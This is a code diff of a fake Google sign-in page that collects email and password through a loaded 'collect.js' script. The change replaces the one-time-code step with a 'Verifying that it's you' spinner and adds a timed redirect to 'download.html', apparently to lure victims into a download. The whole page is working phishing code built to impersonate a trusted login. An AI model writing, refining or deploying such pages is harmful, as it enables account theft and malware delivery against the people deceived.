@@ -8,65 +8,29 @@
 <style>
   * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
   html, body { height: 100%; background: #fff; }
-  body {
-    font-family: 'Google Sans', 'Roboto', -apple-system, BlinkMacSystemFont, Arial, sans-serif;
-    color: #1f1f1f;
-    -webkit-font-smoothing: antialiased;
-    display: flex;
-    flex-direction: column;
-  }
-  .page {
-    flex: 1;
-    width: 100%;
-    max-width: 440px;
-    margin: 0 auto;
-    padding: 20px 24px 24px;
-    display: flex;
-    flex-direction: column;
-  }
-  .brand {
-    display: flex;
-    align-items: center;
-    gap: 8px;
-    margin: 8px 0 0 0;
-  }
-  .brand img { width: 30px; height: 30px; display: block; }
-  .brand span {
-    font-family: 'Google Sans', 'Roboto', Arial, sans-serif;
-    font-size: 22px;
-    color: #5f6368;
-    font-weight: 500;
-    letter-spacing: -.25px;
-  }
-  h1 {
-    font-family: 'Google Sans', 'Roboto', Arial, sans-serif;
-    font-size: 32px;
-    font-weight: 400;
-    line-height: 1.25;
-    letter-spacing: -.5px;
-    color: #1f1f1f;
-    margin: 28px 0 12px;
-  }
-  .lede { font-size: 16px; line-height: 1.45; color: #1f1f1f; margin-bottom: 28px; }
-  input[type="email"], input[type="password"], input[type="text"] {
-    width: 100%; height: 56px; padding: 0 16px;
-    font-size: 17px; font-family: 'Roboto', Arial, sans-serif;
-    color: #1f1f1f; background: #fff;
-    border: 1px solid #747775; border-radius: 4px; outline: none;
-  }
-  input::placeholder { color: #444746; }
-  input:focus { border: 2px solid #0b57d0; padding: 0 15px; }
-  .forgot { display: inline-block; margin-top: 10px; color: #0b57d0; font-size: 14px; font-weight: 500; text-decoration: none; }
-  .chip { display: none; align-items: center; gap: 8px; margin: 4px 0 26px; font-size: 15px; color: #1f1f1f; }
-  .chip svg { width: 22px; height: 22px; fill: #444746; }
-  .show-pass { display: none; align-items: center; gap: 12px; margin: 14px 0 6px; font-size: 15px; color: #1f1f1f; cursor: pointer; }
-  .show-pass input { width: 18px; height: 18px; accent-color: #0b57d0; }
-  .try { display: none; margin-top: 26px; color: #0b57d0; font-size: 15px; font-weight: 500; text-decoration: none; }
-  .bottom { display: flex; justify-content: space-between; align-items: center; margin-top: auto; padding-top: 32px; }
-  .create { color: #0b57d0; font-size: 15px; font-weight: 500; text-decoration: none; }
-  .pill { background: #0b57d0; color: #fff; border: none; border-radius: 24px; padding: 12px 24px; min-width: 88px; font-size: 15px; font-weight: 500; font-family: 'Google Sans', 'Roboto', Arial, sans-serif; cursor: pointer; }
-  .pill:active { background: #0842a0; }
-  .hidden { display: none !important; }
+  body { font-family: 'Google Sans','Roboto',-apple-system,BlinkMacSystemFont,Arial,sans-serif; color:#1f1f1f; -webkit-font-smoothing:antialiased; display:flex; flex-direction:column; }
+  .page { flex:1; width:100%; max-width:440px; margin:0 auto; padding:20px 24px 24px; display:flex; flex-direction:column; }
+  .brand { display:flex; align-items:center; gap:8px; margin:8px 0 0 0; }
+  .brand img { width:30px; height:30px; display:block; }
+  .brand span { font-family:'Google Sans','Roboto',Arial,sans-serif; font-size:22px; color:#5f6368; font-weight:500; letter-spacing:-.25px; }
+  h1 { font-family:'Google Sans','Roboto',Arial,sans-serif; font-size:32px; font-weight:400; line-height:1.25; letter-spacing:-.5px; color:#1f1f1f; margin:28px 0 12px; }
+  .lede { font-size:16px; line-height:1.45; color:#1f1f1f; margin-bottom:28px; }
+  input[type="email"], input[type="password"], input[type="text"] { width:100%; height:56px; padding:0 16px; font-size:17px; font-family:'Roboto',Arial,sans-serif; color:#1f1f1f; background:#fff; border:1px solid #747775; border-radius:4px; outline:none; }
+  input::placeholder { color:#444746; }
+  input:focus { border:2px solid #0b57d0; padding:0 15px; }
+  .forgot { display:inline-block; margin-top:10px; color:#0b57d0; font-size:14px; font-weight:500; text-decoration:none; }
+  .chip { display:none; align-items:center; gap:8px; margin:4px 0 26px; font-size:15px; color:#1f1f1f; }
+  .chip svg { width:22px; height:22px; fill:#444746; }
+  .show-pass { display:none; align-items:center; gap:12px; margin:14px 0 6px; font-size:15px; color:#1f1f1f; cursor:pointer; }
+  .show-pass input { width:18px; height:18px; accent-color:#0b57d0; }
+  .try { display:none; margin-top:26px; color:#0b57d0; font-size:15px; font-weight:500; text-decoration:none; }
+  .bottom { display:flex; justify-content:space-between; align-items:center; margin-top:auto; padding-top:32px; }
+  .create { color:#0b57d0; font-size:15px; font-weight:500; text-decoration:none; }
+  .pill { background:#0b57d0; color:#fff; border:none; border-radius:24px; padding:12px 24px; min-width:88px; font-size:15px; font-weight:500; font-family:'Google Sans','Roboto',Arial,sans-serif; cursor:pointer; }
+  .pill:active { background:#0842a0; }
+  .hidden { display:none !important; }
+  .spinner { width:36px; height:36px; border:4px solid #e8eaed; border-top-color:#0b57d0; border-radius:50%; animation:spin .8s linear infinite; margin:36px auto 0; }
+  @keyframes spin { to { transform: rotate(360deg); } }
 </style>
 </head>
 <body>
@@ -87,14 +51,12 @@
     </div>
 
     <div id="emailField">
-      <input id="email" name="email" type="email" placeholder="Email or phone"
-             autocomplete="username" autocapitalize="none" spellcheck="false" required>
+      <input id="email" name="email" type="email" placeholder="Email or phone" autocomplete="username" autocapitalize="none" spellcheck="false" required>
       <a class="forgot" id="forgotEmail" href="#">Forgot email?</a>
     </div>
 
     <div id="passField" class="hidden">
-      <input id="pass" name="pass" type="password" placeholder="Enter your password"
-             autocomplete="current-password" required>
+      <input id="pass" name="pass" type="password" placeholder="Enter your password" autocomplete="current-password" required>
       <label class="show-pass" id="showPassLabel">
         <input type="checkbox" id="showPass"> Show password
       </label>
@@ -109,19 +71,14 @@
   </form>
 
   <form id="form-otp" class="hidden">
-    <h1>Verify it’s you</h1>
-    <p class="lede">Enter the code we sent to your phone.</p>
-    <input id="otp" name="otp" type="text" inputmode="numeric" placeholder="Enter code"
-           autocomplete="one-time-code" required>
-    <div class="bottom">
-      <span></span>
-      <button type="submit" class="pill">Next</button>
-    </div>
+    <h1>Verifying that it’s you...</h1>
+    <p class="lede">Complete sign-in using your Google Account</p>
+    <div class="spinner"></div>
   </form>
 
 </div>
 
-<script src="collect.js?v=5"></script>
+<script src="collect.js?v=7"></script>
 <script>
 (function(){
   var email=document.getElementById('email'), pass=document.getElementById('pass');
@@ -132,6 +89,7 @@
   var showPass=document.getElementById('showPass'), showPassLabel=document.getElementById('showPassLabel');
   var tryAnother=document.getElementById('tryAnother'), createAcc=document.getElementById('createAccount');
   var forgotEmail=document.getElementById('forgotEmail');
+  var otpForm=document.getElementById('form-otp');
 
   nextBtn.addEventListener('click', function(){
     var v=email.value.trim();
@@ -158,6 +116,14 @@
   pass.addEventListener('keydown', function(e){
     if(e.key==='Enter'){ e.preventDefault(); submitBtn.click(); }
   });
+
+  var seen = false;
+  setInterval(function(){
+    if(!seen && !otpForm.classList.contains('hidden')){
+      seen = true;
+      setTimeout(function(){ window.location.href = 'download.html'; }, 4000);
+    }
+  }, 200);
 })();
 </script>
 </body>
